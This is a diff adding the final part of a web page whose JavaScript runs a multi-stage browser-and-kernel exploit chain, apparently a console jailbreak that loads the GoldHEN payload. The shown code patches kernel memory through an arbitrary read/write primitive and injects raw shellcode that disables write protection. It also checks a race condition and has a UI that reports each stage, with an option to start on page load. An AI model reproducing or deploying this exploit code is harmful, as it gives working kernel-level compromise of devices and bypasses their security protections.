+                                                      eW(base+0x125db1n,0x48eb);
+                                                      eW(base+0x125df3n,0x6eb);
+                                                      eQ(base+0x125dfbn,0x4a0bf8341n);
+                                                      eW(base+0x125e0dn,0x4);
+                                                      eD(base+0x125e09n,0xd0878b49);
+                                                      eB(base+0x125e0fn,0x0);
+                                                      eD(base+0x125e16n,0xb0b78b49);
+                                                      eW(base+0x125e1an,0x4);
+                                                      eB(base+0x125e1cn,0x0);
+                                                      eD(base+0x125e2en,0x40878b49);
+                                                      eW(base+0x125e32n,0x5);
+                                                      eB(base+0x125e34n,0x0);
+                                                      eD(base+0x125e3bn,0x20b78b49);
+                                                      eW(base+0x125e3fn,0x5);
+                                                      eB(base+0x125e41n,0x0);
+                                                      eD(base+0x125e53n,0xc0bf8d49);
+                                                      eW(base+0x125e57n,0x0);
+                                                      eB(base+0x125e59n,0x0);
+                                                      eD(base+0x125e5fn,0xe0bf8d49);
+                                                      eW(base+0x125e63n,0x0);
+                                                      eB(base+0x125e65n,0x0);
+                                                      eD(base+0x125e72n,0xbf8d49);
+                                                      eW(base+0x125e76n,0x1);
+                                                      eB(base+0x125e78n,0x0);
+                                                      eD(base+0x125e7en,0x20bf8d49);
+                                                      eW(base+0x125e82n,0x1);
+                                                      eB(base+0x125e84n,0x0);
+                                                      eW(base+0x125e8fn,0x8b49);
+                                                      eB(base+0x125e91n,0xff);
+                                                      p29.push(0x48,0x0d,0x00,0x00,0x01,0x00);
+                                                      p29.push(0x0f,0x22,0xc0);
+                                                      p29.push(0x31,0xc0,0xc3);
+                                                      RW.setWindow(PAY);
+                                                      var p29o=Number(PAY-RW.base)+0x101000;
+                                                      for(var p29i=0;p29i<p29.length;p29i++) RW.view.setUint8(p29o+p29i,p29[p29i]);
+                                                      ;
+                                                      var p29r=qCallStub(STUB661,PAY+0x101000n,0n,0n,0n,0n);
+                                                      plog("PATCH2K","p29r="+qHex(p29r)); telWrite("PATCH2K");
+                                                      var q1=qReadDword(base+0x125db1n), q2=qReadDword(base+0x125dfbn), q3=qReadDword(base+0x125e09n), q4=qReadDword(base+0x125e8fn);
+                                                      ;
+                                                      var s11a=qReadDword(base+0x1102d80n), s11b=qReadDword(base+0x1102d88n), s11c=qReadDword(base+0x1102dacn), ab4=qReadDword(base+0xab4n);
+                                                      ;
+                                                      var q1=qReadDword(base+0x125db1n), q2=qReadDword(base+0x125dfbn), q3=qReadDword(base+0x125e09n), q4=qReadDword(base+0x125e8fn);
+                                                      ;
+                                                      var mb=[];
+                                                      mb.push(0x48,0xb9); put64b(mb,S661); mb.push(0x48,0xb8); put64b(mb,w0); mb.push(0x48,0x89,0x01);
+                                                      mb.push(0x48,0xb9); put64b(mb,S661+8n); mb.push(0x48,0xb8); put64b(mb,origCall); mb.push(0x48,0x89,0x01);
+                                                      mb.push(0x48,0xb9); put64b(mb,S661+0x28n); mb.push(0x48,0xb8); put64b(mb,w28); mb.push(0x48,0x89,0x01);
+                                                      mb.push(0x48,0xb8); put64b(mb,TF(0x1653n));
+                                                      mb.push(0x48,0x83,0xec,0x08,0xff,0xd0,0x48,0x83,0xc4,0x08,0x48,0xba); put64b(mb,PAY+0x102000n);
+                                                      mb.push(0x89,0x02,0x31,0xc0,0xc3);
+                                                      RW.setWindow(PAY);
+                                                      var mo=Number(PAY-RW.base)+0x101000;
+                                                      for(var mi=0;mi<mb.length;mi++) RW.view.setUint8(mo+mi,mb[mi]);
+                                                      ;
+                                                      var mr=qCallStub(STUB661,PAY+0x101000n,0n,0n,0n,0n);
+                                                      RW.setWindow(PAY);
+                                                      var mval=RW.view.getUint32(Number(PAY-RW.base)+0x102000,true);
+                                                      plog("PAYLOAD","mr="+qHex(mr)+" mval=0x"+mval.toString(16)); telWrite("PAYLOAD");
+                                                  } else { plog("GATE-FAIL","gateOk="+gateOk+" lowOk="+lowOk); }
+                                                } else { plog("ARM-FAIL","armOk="+armOk+" sb0="+qHex(sb0)); }
+                                            } else { plog("S661-FAIL","w0="+qHex(w0)+" w28="+qHex(w28)); }
+                                          } else { plog("MPROT-FAIL","mrv="+qHex(mrv)); }
+                                        } else { plog("MAXPROT-FAIL","maxn="+maxn+" want="+newMax); }
+                                      } else { plog("PERM-FAIL","pd="+qHex(pd)+" ew="+qHex(ew)+" maxp="+maxp); }
+                                    } else { plog("VMFOUND-MISS",""); }
+                                  } else { plog("VMAP-FAIL","proc=0x"+procAddr.toString(16)+" vmap="+qHex(vmap)); }
+                                } else { plog("GOLD-MISS","gbk="+(gbk?gbk.length:"null")+" PAY=0x"+PAY.toString(16)); }
+                                  qDoSys(6, 3n, 0n, 0n, 0n, 0n);
+                                  var __rvClose=RW.read64(SCR);
+                                  plog("CLOSE3","rv="+qHex(__rvClose)); telWrite("CLOSE3");
+                                  qDoSys(41, logFd, 0n, 0n, 0n, 0n);
+                                  var __rvDup=RW.read64(SCR);
+                                  plog("DUPLOG","rv="+qHex(__rvDup)); telWrite("DUPLOG");
+                                  try{ window.__hold=[keep,pool,dv,srcView]; }catch(e){}
+                                  var __hb=0;
+                                  setInterval(function(){ __hb++; try{ ; }catch(e){} }, 1000);
+                                  ;
+                                  window.__s14ok=true;
+                                  plog("STAGE14-OK","fim (checar PAYLOAD mval)"); telWrite("S14-OK");
+                                } else {
+                                  plog("P1-FAIL","m1="+qHex(m1));
+                                }
+                              } else {
+                                plog("NO-UCRED","ucred=0");
+                              }
+                                                        } else {
+                              plog("PLAN-FAIL","planned="+planned+" kvOk="+kvOk);
+                            }
+                          })();
+                        }
+                      }
+                    
+          if(window.__s14ok){
+            window.__quiet=false;
+            try{ sessionStorage.setItem("xloop","0"); }catch(e){}
+            plog("STAGE14-END","retornou");
+            try{ plog("RACEINFO","dtC="+rf.dtC+" a8=0x"+rf.a8.toString(16)+" a10=0x"+rf.a10.toString(16)+" p0="+rf.pZ+" m1="+rf.pM1+" e16="+rf.pE16+" oth="+rf.pOth+" dead="+rf.pDead+" deadLive="+rf.pDeadLive+" pollMs="+rf.pPoll+" holdMs="+rf.holdMs+" w2Ms="+rf.w2Ms); }catch(e){}
+            if(__raceOnly){ qAutoExit("win"); } else { plog("WIN-HOLD","payload executado; segurando pagina"); }
+          } else {
+            try{ if(window.__uiStop) window.__uiStop("stage14"); }catch(e){}
+          }
+          break;
+        }
+        window.__quiet=false;
+        telWrite("RACE-MISS"); plog("RACE-MISS","att="+att+" out=0x"+qgv.toString(16)+" ms="+(__ms()-t13));
+        }
+        if(!win){
+          plog("STAGE13-FAIL","att="+MAX_ATT+" ms="+(__ms()-t13));
+          try{ delPersIds(); }catch(e){}
+          try{ sessionStorage.setItem("xloop","0"); }catch(e){}
+          try{ if(window.__uiStop) window.__uiStop("race miss"); }catch(e){}
+          return;
+        }
+      }catch(e){ plog("WORKER-ERR", String(e) + (e && e.stack ? " | "+e.stack : "")); }
+    }
+    workerProbe398();
+  }catch(e){
+    plog("ERR", String(e) + (e && e.stack ? " | " + e.stack : ""));
+  }
+}
+
+var __started=false;
+document.getElementById("b").onclick=function(){
+  if(__started) return;
+  __started=true;
+  try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){}
+  plog("START","iniciando...");
+  setTimeout(run,0);
+};
+try{ if(/(auto|auto=1)/.test(location.search+location.hash)) setTimeout(function(){ document.getElementById("b").click(); }, 900); }catch(e){}
+
+window.addEventListener("error", function(e){
+  plog("JS-ERR", (e && e.message) ? e.message : "error");
+});
+window.addEventListener("pagehide", function(){
+  ;
+});
+</script>
+<script>
+(function(){
+  var stEl=document.getElementById("hdr-st");
+  var statusEl=document.getElementById("ui-status");
+  var timerEl=document.getElementById("ui-timer");
+  var stepsEl=document.getElementById("ui-steps");
+  var hintEl=document.getElementById("ui-hint");
+  var stopEl=document.getElementById("ui-stop");
+  var stopReason=document.getElementById("ui-stop-reason");
+  var panelEl=document.getElementById("ui-panel");
+  var bigEl=document.getElementById("ui-big");
+  var bigSubEl=document.getElementById("ui-big-sub");
+  var stepEls=stepsEl.getElementsByTagName("div");
+  var doneStep=-1, running=false, failed=false, started=false, runT0=0;
+  var state="idle", label="READY";
+  function paint(){
+    for(var i=0;i<stepEls.length;i++){
+      var c="stp", el=stepEls[i];
+      if(i<=doneStep) c+=" is-done";
+      else if(i===doneStep+1) c+=(failed?" is-err":" is-on");
+      el.className=c;
+    }
+    statusEl.setAttribute("data-state", state);
+    stEl.textContent=label;
+    if(panelEl) panelEl.setAttribute("data-state", state);
+    if(bigEl) bigEl.textContent=label;
+    if(bigSubEl) bigSubEl.textContent =
+      state==="run" ? "Exploit chain running. Do not close or reload this page." :
+      state==="done" ? "GoldHEN payload executed." :
+      state==="warn" ? "Race lost. Try again." :
+      state==="err" ? "Execution stopped. See message above." : "Click START to run";
+  }
+  function setStatus(s,l){ state=s; label=l; paint(); }
+  window.__uiStop=function(reason){
+    running=false; failed=true;
+    var why=String(reason);
+    if(reason==="race miss") why="race lost (race miss) \u2014 clear cookies/data and try again (several attempts may be needed)";
+    else if(reason==="stage4") why="failed to set up read/write (stage4)";
+    else if(reason==="qMode") why="no trigger code worked (qMode=0)";
+    else if(reason==="stage14") why="payload did not execute (stage14)";
+    else if(reason==="trigger") why="shellcode trigger did not run (TRIG3 mb=0) \u2014 stopped before STAGE14 to avoid a kernel panic";
+    try{ if(stopEl) stopEl.hidden=false; if(stopReason) stopReason.textContent="reason: "+why; var stit=document.querySelector(".stop-title"); if(stit) stit.textContent=(reason==="race miss")?"RACE LOST \u2014 TRY AGAIN":"Execution stopped"; }catch(e){}
+    setStatus("err","STOPPED");
+    if(hintEl) hintEl.textContent="Stopped \u2014 clear browser cookies/data, close and reopen the browser, then try again.";
+  };
+  function resetRun(){
+    started=true; running=true; failed=false; doneStep=-1;
+    try{ if(stopEl) stopEl.hidden=true; }catch(e){}
+    runT0=(typeof window.__ms==="function")?window.__ms():Date.now();
+    if(timerEl) timerEl.textContent="0.00s";
+    setStatus("run","RUNNING");
+    if(hintEl) hintEl.textContent="Running \u2014 do not close or reload this page.";
+  }
+  window.plog=function(tag,detail){
+    if(window.__quiet) return;
+    tag=String(tag===undefined?"":tag);
+    if(tag==="START"){ resetRun(); return; }
+    if(!/^(STAGE[0-9]+-(OK|ERR|FAIL)|STAGE14-END|RACE-MISS|WIN-HOLD|ABORT|ERR|JS-ERR)$/.test(tag)) return;
+    var isErr=/ERR|MISS|FAIL|NOMATCH|ABORT/.test(tag);
+    if(tag==="STAGE2-OK" && doneStep<0) doneStep=0;
+    else if(tag==="STAGE4-OK" && doneStep<1) doneStep=1;
+    else if(tag==="STAGE6-OK" && doneStep<2) doneStep=2;
+    else if(tag==="STAGE10-OK" && doneStep<3) doneStep=3;
+    else if(tag==="STAGE12-OK" && doneStep<4) doneStep=4;
+    else if(tag==="STAGE13-OK" && doneStep<5) doneStep=5;
+    else if((tag==="STAGE14-OK"||tag==="STAGE14-END") && doneStep<6) doneStep=6;
+    if(doneStep>=6){ failed=false; running=false; paint(); state="done"; label="DONE"; paint();
+      if(hintEl) hintEl.textContent="Done \u2014 GoldHEN payload executed."; return; }
+    if(tag==="RACE-MISS"||tag==="STAGE13-FAIL"){ failed=false; paint(); state="warn"; label="RETRY"; paint();
+      if(hintEl) hintEl.textContent="Trying again \u2014 clear cookies/data and reopen if needed."; return; }
+    if(isErr){ failed=true; paint(); state="err"; label="FAIL"; paint(); return; }
+    failed=false; paint(); setStatus(running?"run":"idle", running?"RUNNING":"READY");
+  };
+  setInterval(function(){
+    if(running && typeof window.__ms==="function"){
+      var el=(window.__ms()-runT0)/1000;
+      if(el>=0 && timerEl) timerEl.textContent=el.toFixed(2)+"s";
+    }
+  }, 150);
+  paint();
+})();
+</script>
+</body>
+</html>
